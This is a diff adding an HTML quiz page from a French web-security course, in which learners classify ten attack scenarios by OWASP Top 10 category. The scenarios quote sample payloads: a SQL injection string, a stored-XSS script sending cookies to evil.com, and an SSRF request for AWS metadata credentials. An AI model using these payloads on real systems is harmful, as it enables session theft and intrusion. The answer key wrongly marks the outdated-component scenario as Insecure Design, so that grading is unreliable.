@@ -1,0 +1,207 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+  <meta charset="UTF-8">
+  <meta name="referrer" content="no-referrer">
+  <meta http-equiv="X-Content-Type-Options" content="nosniff">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <meta http-equiv="Content-Security-Policy" content="default-src 'self'; script-src 'self' 'unsafe-inline' https://cdnjs.cloudflare.com https://cdn.tailwindcss.com https://cdn.jsdelivr.net https://unpkg.com; style-src 'self' 'unsafe-inline' https://fonts.googleapis.com https://cdnjs.cloudflare.com https://cdn.jsdelivr.net; img-src 'self' data: blob:; font-src 'self' https://fonts.gstatic.com https://fonts.googleapis.com; connect-src 'self' http://localhost:4000 https://api.alaaelhussein.fr; object-src 'none'; base-uri 'self';">
+  <title>Vulnerability Classifier | S01 Sécurité Web</title>
+  <link rel="stylesheet" href="../../shared.css">
+  <style>
+    body { background-image: radial-gradient(ellipse 70% 40% at 50% 0%, rgba(239,68,68,0.08), transparent 60%); }
+    .proj-wrap { max-width: 760px; margin: 0 auto; padding: 2rem 1.4rem 3rem; }
+    .proj-banner {
+      background: rgba(239,68,68,0.06); border: 1px solid rgba(239,68,68,0.2);
+      border-radius: 14px; padding: 1.5rem; margin-bottom: 2rem;
+      display: flex; align-items: center; gap: 1.2rem;
+    }
+    .scenario-card {
+      background: var(--glass); border: 1px solid var(--border); border-radius: var(--radius);
+      padding: 1.5rem; margin-bottom: 1rem;
+    }
+    .scenario-card.correct { border-color: rgba(63,185,80,0.45); background: rgba(63,185,80,0.04); }
+    .scenario-card.wrong   { border-color: rgba(239,68,68,0.45); background: rgba(239,68,68,0.04); }
+    .scenario-num { font-size: 0.7rem; font-weight: 700; color: var(--sec); font-family: monospace; margin-bottom: 0.5rem; }
+    .scenario-text { font-size: 0.92rem; line-height: 1.6; color: #c9d1d9; margin-bottom: 1rem; padding: 0.9rem; background: rgba(0,0,0,0.25); border-radius: 8px; border-left: 3px solid var(--sec); }
+    .cat-grid { display: grid; grid-template-columns: repeat(auto-fill, minmax(180px, 1fr)); gap: 0.5rem; margin-bottom: 0.8rem; }
+    .cat-btn {
+      padding: 0.5rem 0.7rem; border: 1px solid var(--border);
+      border-radius: 8px; background: rgba(255,255,255,0.03);
+      cursor: pointer; font-size: 0.79rem; font-weight: 600;
+      color: var(--muted); transition: all 0.18s; text-align: center;
+    }
+    .cat-btn:hover { border-color: rgba(239,68,68,0.4); background: rgba(239,68,68,0.07); color: var(--text); }
+    .cat-btn.selected { border-color: var(--sec); background: rgba(239,68,68,0.12); color: var(--sec); }
+    .cat-btn.correct-ans { border-color: var(--green); background: rgba(63,185,80,0.12); color: var(--green); }
+    .cat-btn.wrong-ans   { border-color: var(--sec); background: rgba(239,68,68,0.12); color: #fca5a5; text-decoration: line-through; }
+    .expl { display: none; font-size: 0.82rem; padding: 0.65rem 0.85rem; border-radius: 8px; margin-top: 0.5rem; line-height: 1.5; }
+    .expl.ok  { display: block; background: rgba(63,185,80,0.08); color: #aff3c4; border: 1px solid rgba(63,185,80,0.25); }
+    .expl.err { display: block; background: rgba(239,68,68,0.08); color: #fca5a5; border: 1px solid rgba(239,68,68,0.25); }
+    .score-panel { background: var(--glass); border: 1px solid var(--border); border-radius: var(--radius); padding: 1.5rem; text-align: center; margin-top: 2rem; display: none; }
+    .score-num { font-size: 3.5rem; font-weight: 800; }
+    .score-num.good { color: var(--green); }
+    .score-num.bad  { color: var(--sec); }
+    .progress-steps { display: flex; gap: 0.3rem; margin: 1rem 0 1.5rem; justify-content: center; }
+    .step-dot { width: 10px; height: 10px; border-radius: 50%; background: var(--faint); transition: background 0.3s; }
+    .step-dot.done { background: var(--green); }
+    .step-dot.current { background: var(--sec); }
+  </style>
+</head>
+<body>
+<header class="site-header">
+  <span class="header-title">🛡️ Sécurité Web</span>
+  <span class="header-sub">S01 — Vulnerability Classifier</span>
+  <a class="back-link" href="../cours.html">← Cours S01</a>
+</header>
+
+<div class="proj-wrap">
+  <div class="proj-banner">
+    <div style="font-size:2.5rem;flex-shrink:0">🎮</div>
+    <div>
+      <h2 style="font-size:1.1rem;font-weight:700;color:var(--sec);margin-bottom:0.3rem">Vulnerability Classifier</h2>
+      <p style="font-size:0.83rem;color:var(--muted)">10 scénarios d'attaque réels. Identifiez la catégorie OWASP Top 10 correcte. Score final et explications détaillées.</p>
+    </div>
+  </div>
+
+  <div style="display:flex;justify-content:space-between;align-items:center;margin-bottom:1rem;font-size:0.82rem;color:var(--muted)">
+    <span>Progression : <strong id="prog-txt" style="color:var(--text)">0 / 10</strong></span>
+    <span>Score : <strong id="score-txt" style="color:var(--green)">0</strong> pts</span>
+  </div>
+  <div class="progress-steps" id="dots"></div>
+
+  <div id="scenarios"></div>
+
+  <div class="score-panel" id="score-panel">
+    <div style="font-size:1rem;color:var(--muted);margin-bottom:0.4rem">Score final</div>
+    <div class="score-num" id="final-score"></div>
+    <div style="font-size:0.85rem;color:var(--muted);margin:0.5rem 0 1.5rem" id="final-msg"></div>
+    <button class="btn btn-sec" onclick="restart()">🔄 Recommencer</button>
+    <a href="../exercices.html" class="btn btn-blue" style="margin-left:0.5rem">→ Exercices</a>
+    <a href="../../quiz/quiz.html?module=S01" class="btn btn-primary" style="margin-left:0.5rem">📝 QCM</a>
+  </div>
+</div>
+
+<script src="../../shared.js" defer></script>
+<script>
+const SCENARIOS = [
+  { text: "Un attaquant entre `' OR 1=1 --` dans le champ email d'un formulaire de connexion. La requête SQL retourne tous les utilisateurs et l'attaquant se connecte comme le premier.", answer: 2, expl: "SQL Injection (A03). La chaîne injectée modifie la logique de la requête SQL. Prévention : requêtes paramétrées." },
+  { text: "En changeant l'URL de /account/profile?id=42 à id=43, un utilisateur voit le profil d'un autre client et peut le modifier.", answer: 0, expl: "Broken Access Control (A01) — IDOR. L'application ne vérifie pas que l'utilisateur 42 a le droit de voir/modifier le profil 43." },
+  { text: "Un site stocke les mots de passe en MD5 sans sel. Suite à une fuite de la base de données, les mots de passe sont craqués en quelques minutes via des rainbow tables.", answer: 1, expl: "Cryptographic Failures (A02). MD5 est un algorithme faible, sans sel, non adapté au stockage de mots de passe. bcrypt/argon2 sont nécessaires." },
+  { text: "Le message d'erreur d'un serveur expose : 'Connection to 10.0.0.5:5432 failed, psycopg2.OperationalError: user admin'. L'IP interne et les identifiants partiels sont visibles.", answer: 4, expl: "Security Misconfiguration (A05). Les messages d'erreur verbeux en production exposent la structure interne. Les erreurs doivent être loguées côté serveur, non affichées à l'utilisateur." },
+  { text: "Un attaquant insère `<script>document.location='https://evil.com/steal?c='+document.cookie</script>` dans un commentaire d'un forum. Tous les visiteurs qui voient le commentaire voient leurs cookies volés.", answer: 5, expl: "Injection (A03) — XSS Stored. L'application ne sanitise pas les entrées utilisateur avant de les afficher. Prévention : htmlEscape + CSP." },
+  { text: "Un serveur utilise Apache 2.2.15 avec une vulnérabilité connue CVE-2011-3192 (DoS via Range headers) jamais patchée.", answer: 3, expl: "Vulnerable & Outdated Components (A06). Ne pas mettre à jour ses dépendances expose à des vulnérabilités connues et publiques." },
+  { text: "Un utilisateur peut accéder à /admin/users sans être administrateur car le middleware de vérification des rôles n'est pas appliqué sur cette route.", answer: 0, expl: "Broken Access Control (A01). Absence de contrôle d'accès sur une route d'administration. Chaque route sensible doit vérifier les autorisations." },
+  { text: "Un site envoie des données de paiement sur HTTP (non chiffré) car le développeur a oublié de configurer HTTPS.", answer: 1, expl: "Cryptographic Failures (A02). Transmettre des données sensibles sans chiffrement (HTTP vs HTTPS/TLS) expose à l'interception (man-in-the-middle)." },
+  { text: "Un serveur reçoit une requête avec l'URL cible `http://169.254.169.254/latest/meta-data/` (endpoint AWS metadata). Le serveur fait la requête et retourne les credentials IAM.", answer: 7, expl: "SSRF — Server-Side Request Forgery (A10). L'attaquant force le serveur à faire des requêtes vers des ressources internes (ici les métadonnées AWS). Prévention : allowlist d'URLs." },
+  { text: "Aucun log d'authentification n'est conservé. Un attaquant réalise 50 000 tentatives de connexion brute force sur l'API sans qu'aucune alerte ne soit déclenchée.", answer: 6, expl: "Security Logging & Monitoring Failures (A09). L'absence de logs empêche la détection d'attaques. Les tentatives répétées doivent déclencher des alertes et des blocages." },
+];
+
+const CATEGORIES = [
+  'A01 — Broken Access Control',
+  'A02 — Cryptographic Failures',
+  'A03 — Injection',
+  'A04 — Insecure Design',
+  'A05 — Security Misconfiguration',
+  'A03 — Injection (XSS)',
+  'A09 — Logging Failures',
+  'A10 — SSRF',
+];
+
+let answered = 0, score = 0;
+
+function init() {
+  const dots = document.getElementById('dots');
+  dots.innerHTML = SCENARIOS.map((_, i) => `<div class="step-dot" id="dot-${i}"></div>`).join('');
+  document.getElementById('dot-0').classList.add('current');
+
+  const container = document.getElementById('scenarios');
+  container.innerHTML = SCENARIOS.map((s, i) => {
+    const cats = CATEGORIES.map((c, ci) => `<button class="cat-btn" onclick="select(${i},${ci},this)">${c}</button>`).join('');
+    return `
+    <div class="scenario-card" id="sc-${i}" ${i > 0 ? 'style="display:none"' : ''}>
+      <div class="scenario-num">SCÉNARIO ${i+1} / 10</div>
+      <div class="scenario-text">${s.text}</div>
+      <div class="cat-grid">${cats}</div>
+      <button class="btn btn-sec" id="val-${i}" onclick="validate(${i})" disabled>Valider ma réponse</button>
+      <div class="expl" id="expl-${i}"></div>
+    </div>`;
+  }).join('');
+}
+
+function select(si, ci, btn) {
+  const card = document.getElementById('sc-' + si);
+  card.querySelectorAll('.cat-btn').forEach(b => b.classList.remove('selected'));
+  btn.classList.add('selected');
+  btn.dataset.choice = ci;
+  document.getElementById('val-' + si).disabled = false;
+}
+
+function validate(si) {
+  const s = SCENARIOS[si];
+  const card = document.getElementById('sc-' + si);
+  const btns = card.querySelectorAll('.cat-btn');
+  const selected = Array.from(btns).find(b => b.classList.contains('selected'));
+  if (!selected) return;
+  const choice = parseInt(selected.dataset.choice);
+  const expl = document.getElementById('expl-' + si);
+
+  btns.forEach((b, i) => {
+    if (i === s.answer) b.classList.add('correct-ans');
+    else if (b.classList.contains('selected')) b.classList.add('wrong-ans');
+    b.disabled = true;
+  });
+  document.getElementById('val-' + si).disabled = true;
+
+  if (choice === s.answer) {
+    score++;
+    expl.className = 'expl ok';
+    expl.innerHTML = '✅ <strong>Correct !</strong> ' + s.expl;
+    card.classList.add('correct');
+  } else {
+    expl.className = 'expl err';
+    expl.innerHTML = '❌ <strong>Incorrect.</strong> ' + s.expl;
+    card.classList.add('wrong');
+  }
+
+  answered++;
+  document.getElementById('prog-txt').textContent = answered + ' / 10';
+  document.getElementById('score-txt').textContent = score;
+  document.getElementById('dot-' + si).classList.remove('current');
+  document.getElementById('dot-' + si).classList.add('done');
+
+  setTimeout(() => {
+    if (si + 1 < SCENARIOS.length) {
+      document.getElementById('sc-' + (si+1)).style.display = '';
+      document.getElementById('dot-' + (si+1)).classList.add('current');
+      document.getElementById('sc-' + (si+1)).scrollIntoView({ behavior:'smooth', block:'start' });
+    } else {
+      showFinal();
+    }
+  }, 1800);
+}
+
+function showFinal() {
+  const panel = document.getElementById('score-panel');
+  const num   = document.getElementById('final-score');
+  const msg   = document.getElementById('final-msg');
+  panel.style.display = 'block';
+  num.textContent = score + ' / 10';
+  num.className = 'score-num ' + (score >= 7 ? 'good' : 'bad');
+  if (score === 10) msg.textContent = '🏆 Parfait ! Vous maîtrisez les catégories OWASP Top 10.';
+  else if (score >= 7) msg.textContent = '✅ Très bien ! Relisez les scénarios incorrects pour consolider.';
+  else if (score >= 5) msg.textContent = '📚 Pas mal, mais relisez le cours S01 pour les catégories manquantes.';
+  else msg.textContent = '🔄 Relisez le cours sur le Top 10 OWASP avant de recommencer.';
+  panel.scrollIntoView({ behavior: 'smooth', block: 'center' });
+}
+
+function restart() {
+  answered = 0; score = 0;
+  document.getElementById('score-panel').style.display = 'none';
+  init();
+}
+
+init();
+</script>
+</body>
+</html>
